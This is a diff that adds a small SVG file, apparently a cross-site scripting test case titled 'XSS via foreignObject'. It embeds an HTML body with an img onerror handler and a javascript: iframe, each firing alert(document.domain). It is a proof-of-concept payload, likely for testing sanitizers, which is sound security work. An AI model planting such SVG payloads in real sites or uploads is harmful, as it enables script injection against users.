@@ -1,0 +1,9 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="500" height="500">
+<foreignObject width="500" height="500">
+<body xmlns="http://www.w3.org/1999/xhtml">
+<h1>XSS via foreignObject</h1>
+<img src=x onerror="alert(document.domain)">
+<iframe src="javascript:alert(document.domain)"></iframe>
+</body>
+</foreignObject>
+</svg>
